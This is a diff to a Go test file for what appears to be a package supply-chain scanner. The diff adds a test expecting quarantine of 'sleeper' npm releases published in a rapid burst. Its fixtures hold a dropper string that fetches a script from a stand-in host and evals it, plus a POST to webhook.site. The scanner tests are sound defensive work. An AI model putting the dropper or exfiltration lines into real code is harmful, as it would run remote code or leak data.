@@ -35,7 +35,7 @@ func TestLockdiffAndProxyChooseSameBaselineForAddedPackages(t *testing.T) {
 	dropperCode := `fetch("https://payload.example/stage2.js").then((r) => r.text()).then((src) => eval(src));` + "\n"
 	suspiciousCode := `fetch("https://webhook.site/abc-123", { method: "POST", body: "hi" });` + "\n"
 	esutilsObf := `var re = /[\xAA\xB5\xBA\xC0-\xD6\xD8-\xF6\xF8-\u02C1\u02C6-\u02D1\u02E0-\u02E4\u02EC\u02EE\u0370-\u0374\u0376\u0377\u037A-\u037D\u037F\u0386\u0388-\u038A\u038C\u038E-\u03A1\u03A3-\u03F5\u03F7-\u0481]/; exports.ok = re;` + "\n"
-	esutilsV2 := esutilsObf + `function fromCP(cp) { return String.fromCharCode(Math.floor((cp - 0x10000) / 0x400) + 0xD800) + String.fromCharCode(((cp - 0x10000) % 0x400) + 0xDC00); } exports.fromCP = fromCP;` + "\n"
+	esutilsV2 := esutilsObf + `function fromCodePoint(cp) { if (cp <= 0xFFFF) { return String.fromCharCode(cp); } var cu1 = String.fromCharCode(Math.floor((cp - 0x10000) / 0x400) + 0xD800); var cu2 = String.fromCharCode(((cp - 0x10000) % 0x400) + 0xDC00); return cu1 + cu2; } exports.fromCodePoint = fromCodePoint;` + "\n"
 	mcpAjv := `exports.compile = (src) => new Function("data", src);` + "\n"
 	mcpBase64 := `function encodeBase64(bytes) {
   let binary = "";
@@ -113,6 +113,20 @@ exports.encodeBase64 = encodeBase64;
 				"1.0.0": mkJS("sleeper-env-net", "1.0.0", map[string]string{"index.js": cleanCode}, now.Add(-30*24*time.Hour)),
 				"1.0.1": mkJS("sleeper-env-net", "1.0.1", map[string]string{"index.js": envNetCode + "// 1\n"}, now.Add(-10*24*time.Hour)),
 				"1.0.2": mkJS("sleeper-env-net", "1.0.2", map[string]string{"index.js": envNetCode + "// 2\n"}, now.Add(-1*time.Hour)),
+			},
+			wantPrev:     "1.0.0",
+			wantDecision: model.DecisionQuarantine,
+		},
+		{
+			name:    "sleeper_aged_rapid_burst_quarantines_both",
+			pkg:     "sleeper-burst-parity",
+			target:  "1.0.3",
+			profile: policy.ProfileBalanced,
+			releases: map[string]relSpec{
+				"1.0.0": mkJS("sleeper-burst-parity", "1.0.0", map[string]string{"index.js": cleanCode}, now.Add(-60*24*time.Hour)),
+				"1.0.1": mkJS("sleeper-burst-parity", "1.0.1", map[string]string{"index.js": envNetCode + "// 1\n"}, now.Add(-30*24*time.Hour)),
+				"1.0.2": mkJS("sleeper-burst-parity", "1.0.2", map[string]string{"index.js": envNetCode + "// 2\n"}, now.Add(-30*24*time.Hour+time.Hour)),
+				"1.0.3": mkJS("sleeper-burst-parity", "1.0.3", map[string]string{"index.js": envNetCode + "// 3\n"}, now.Add(-1*time.Hour)),
 			},
 			wantPrev:     "1.0.0",
 			wantDecision: model.DecisionQuarantine,
